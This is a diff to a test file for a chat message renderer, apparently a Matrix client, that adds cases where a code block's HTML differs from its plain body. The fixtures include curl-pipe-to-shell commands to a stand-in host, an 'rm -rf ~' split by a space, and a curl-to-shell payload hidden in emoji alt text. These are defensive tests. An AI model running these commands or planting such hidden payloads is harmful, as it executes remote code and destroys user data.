@@ -390,6 +390,17 @@ describe("renderMessageText on HTML from a formatter without fences", () => {
     ["HTML that shows a fence across a block's edge", "```\nx\n```", "```<br><ul><li>x</li></ul>```"],
     ["HTML whose code isn't the body's", "```sh\ncurl https://example.com/x | sh\n```", "```sh<br>echo hello<br>```"],
     ["HTML whose code differs only in punctuation", "```sh\nrm -rf /tmp\n```", "```sh<br>rm -rf ./tmp<br>```"],
+    ["code a space splits into another argument", "```sh\nrm -rf ~ /.cache/x\n```", "```sh<br>rm -rf ~/.cache/x<br>```"],
+    [
+      "code whose line break the HTML shows as a space",
+      "```sh\n# see the docs:\ncurl https://example.com/x | sh\n```",
+      "```sh<br># see the docs: curl https://example.com/x | sh<br>```",
+    ],
+    [
+      "code a custom emoji's alt text hides",
+      "```sh\necho ok :;curl${IFS}example.com/x|sh;:\n```",
+      '```sh<br>echo ok <img data-mx-emoticon src="mxc://e/party" alt=":;curl${IFS}example.com/x|sh;:"><br>```',
+    ],
     [
       "code whose link goes somewhere the body doesn't say",
       "```md\n[docs](https://example.com/b)\n```",
